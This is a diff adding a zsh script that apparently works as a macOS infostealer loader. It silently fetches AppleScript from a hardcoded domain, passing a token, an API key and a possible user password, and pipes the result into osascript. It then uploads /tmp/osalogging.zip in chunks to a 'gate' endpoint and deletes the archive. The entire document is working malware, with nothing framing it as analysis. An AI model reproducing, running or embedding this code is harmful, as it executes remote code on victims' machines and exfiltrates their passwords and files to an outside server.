@@ -1,0 +1,73 @@
+#!/bin/zsh
+daemon_function() {
+    exec </dev/null
+    exec >/dev/null
+    exec 2>/dev/null
+    local domain="detroitconcretecontractor.com"
+    local token="85cb26206d920216eee0c5f67e8de516b4d55bd1752025bb3c08a069a44fdbdf"
+    local api_key="5190ef1733183a0dc63fb623357f56d6"
+    local file="/tmp/osalogging.zip"
+    if [ $# -gt 0 ]; then
+        curl -k -s --max-time 30 \
+            -H "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36" \
+            -H "api-key: $api_key" \
+            "http://$domain/dynamic?txd=$token&pwd=$1" | osascript
+    else
+        curl -k -s --max-time 30 \
+            -H "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36" \
+            -H "api-key: $api_key" \
+            "http://$domain/dynamic?txd=$token" | osascript
+    fi
+    if [ $? -ne 0 ]; then
+        exit 1
+    fi
+    if [[ ! -f "$file" || ! -s "$file" ]]; then
+        return 1
+    fi
+    local CHUNK_SIZE=$((10 * 1024 * 1024))
+    local MAX_RETRIES=8
+    local upload_id=$(date +%s)-$(openssl rand -hex 8 2>/dev/null || echo $RANDOM$RANDOM)
+    local total_size
+    total_size=$(stat -f %z "$file" 2>/dev/null || stat -c %s "$file")
+    if [[ -z "$total_size" || "$total_size" -eq 0 ]]; then
+        return 1
+    fi
+    local total_chunks=$(( (total_size + CHUNK_SIZE - 1) / CHUNK_SIZE ))
+    local i=0
+    while (( i < total_chunks )); do
+        local offset=$((i * CHUNK_SIZE))
+        local chunk_size=$CHUNK_SIZE
+        (( offset + chunk_size > total_size )) && chunk_size=$((total_size - offset))
+        local success=0
+        local attempt=1
+        while (( attempt <= MAX_RETRIES && success == 0 )); do
+            http_code=$(dd if="$file" bs=1 skip=$offset count=$chunk_size 2>/dev/null | \
+                curl -k -s -X PUT \
+                --data-binary @- \
+                -H "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36" \
+                -H "api-key: $api_key" \
+                --max-time 180 \
+                -o /dev/null \
+                -w "%{http_code}" \
+                "http://$domain/gate?buildtxd=$token&upload_id=$upload_id&chunk_index=$i&total_chunks=$total_chunks" 2>/dev/null)
+            curl_status=$?
+            if [[ $curl_status -eq 0 && $http_code -ge 200 && $http_code -lt 300 ]]; then
+                success=1
+            else
+                ((attempt++))
+                sleep $((3 + attempt * 2))
+            fi
+        done
+        if (( success == 0 )); then
+            return 1
+        fi
+        ((i++))
+    done
+    rm -f "$file"
+    return 0
+}
+if daemon_function "$@" & then
+    exit 0
+else
+    exit 1
+fi
